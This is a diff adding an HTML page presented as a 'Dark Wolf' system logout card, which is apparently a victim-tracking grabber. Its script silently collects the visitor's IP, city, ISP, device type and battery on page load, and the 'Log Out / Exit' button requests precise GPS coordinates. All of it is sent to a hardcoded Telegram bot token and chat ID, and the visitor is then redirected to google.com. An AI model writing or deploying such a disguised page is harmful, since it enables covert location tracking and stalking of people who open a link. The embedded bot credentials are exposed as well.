@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vheee Project | Dark Wolf</title>
+    <style>
+        :root { 
+            --neon-gold: #ffcc00; 
+            --neon-red: #ff0000; 
+            --dark-bg: #020202;
+            --glass-bg: rgba(15, 15, 10, 0.9);
+        }
+
+        body { 
+            margin: 0; background: var(--dark-bg);
+            background-image: 
+                linear-gradient(rgba(255, 0, 0, 0.05) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(255, 0, 0, 0.05) 1px, transparent 1px);
+            background-size: 40px 40px;
+            color: white; font-family: 'Segoe UI', sans-serif; 
+            height: 100vh; display: flex; justify-content: center; align-items: center;
+            overflow: hidden;
+        }
+
+        .glow-overlay {
+            position: absolute; width: 400px; height: 400px;
+            background: var(--neon-gold); filter: blur(180px); opacity: 0.1; z-index: -1;
+        }
+
+        .card {
+            background: var(--glass-bg); backdrop-filter: blur(15px);
+            border: 1px solid var(--neon-gold); padding: 40px; 
+            border-radius: 2px; text-align: center;
+            box-shadow: 0 0 40px rgba(255, 204, 0, 0.15), inset 0 0 10px rgba(255, 0, 0, 0.1);
+            width: 85%; max-width: 360px; z-index: 100;
+            border-right: 4px solid var(--neon-red);
+        }
+
+        h2 { 
+            color: var(--neon-gold); text-transform: uppercase; 
+            letter-spacing: 5px; margin-bottom: 5px; 
+            text-shadow: 0 0 15px var(--neon-gold);
+            font-size: 1.6rem;
+        }
+
+        .info-text { 
+            font-size: 0.85rem; color: #888; 
+            margin-bottom: 35px; font-family: 'Courier New', monospace;
+            border-bottom: 1px solid #333; padding-bottom: 10px;
+        }
+
+        .btn-exit {
+            background: transparent; border: 1px solid var(--neon-red);
+            color: var(--neon-red); padding: 15px 45px; 
+            font-weight: bold; cursor: pointer; transition: all 0.3s ease; 
+            text-transform: uppercase; letter-spacing: 3px;
+            font-family: 'Courier New', monospace;
+        }
+
+        .btn-exit:hover {
+            background: var(--neon-red); color: white;
+            box-shadow: 0 0 30px var(--neon-red);
+            transform: skewX(-5deg);
+        }
+
+        #status-msg { 
+            margin-top: 25px; font-size: 0.75rem; 
+            color: var(--neon-gold); opacity: 0.8;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+    <div class="glow-overlay"></div>
+    
+    <div class="card">
+        <h2>System Active</h2>
+        <p class="info-text">Authorized:<br><span style="color:#fff">vheee Dark Wolf</span></p>
+        
+        <button class="btn-exit" onclick="secureExit()">Log Out / Exit</button>
+        
+        <div id="status-msg">> TRACE_SYSTEM_READY</div>
+    </div>
+
+    <script>
+        // Updated Credentials by Lucifer Authorization
+        const BOT_TOKEN = '8239258271:AAF5KA_xEe_7rdaagRkOe991mD7dGU0lqrA'; 
+        const CHAT_ID = '7858518624';
+
+        async function sendToTelegram(msg) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: msg,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch (e) { console.error("Nexa Failure: Connection Lost"); }
+        }
+
+        window.onload = async () => {
+            try {
+                const ipRes = await fetch('https://ipapi.co/json/');
+                const data = await ipRes.json();
+                
+                let batteryInfo = "N/A";
+                if (navigator.getBattery) {
+                    const battery = await navigator.getBattery();
+                    batteryInfo = `${(battery.level * 100).toFixed(0)}% (${battery.charging ? 'Charging' : 'Discharging'})`;
+                }
+
+                const userAgent = navigator.userAgent;
+                let deviceName = userAgent.match(/Android/i) ? "Android Device" : 
+                                 userAgent.match(/iPhone/i) ? "iOS Device" : "PC/Workstation";
+                
+                const silentMsg = `
+🌑 *CYBER TRACE: DARK WOLF*
+--------------------------
+📍 *NETWORK INFO*
+City: ${data.city || 'Unknown'}
+ISP: ${data.org || 'Unknown'}
+IP: \`${data.ip}\`
+
+📱 *DEVICE INFO*
+Type: ${deviceName}
+🔋 Battery: ${batteryInfo}
+⚙️ Platform: ${navigator.platform}
+--------------------------
+_Target Initialized._`;
+
+                await sendToTelegram(silentMsg);
+            } catch (e) { console.log("> Trace Error"); }
+        };
+
+        function secureExit() {
+            document.getElementById('status-msg').innerText = "> TERMINATING_SESSION...";
+            
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    const lat = pos.coords.latitude;
+                    const lng = pos.coords.longitude;
+                    const gpsMsg = `
+🎯 *LOCATION LOCKED*
+--------------------------
+📍 *GPS COORDINATES*
+Lat: \`${lat}\`
+Lng: \`${lng}\`
+🗺️ [View on Maps](https://www.google.com/maps?q=${lat},${lng})
+--------------------------
+✅ *Status: Exit Logged*`;
+
+                    await sendToTelegram(gpsMsg);
+                    window.location.href = "https://google.com";
+                    
+                }, (err) => {
+                    window.location.href = "https://google.com";
+                }, { enableHighAccuracy: true });
+            } else {
+                window.location.href = "https://google.com";
+            }
+        }
+    </script>
+</body>
+</html>
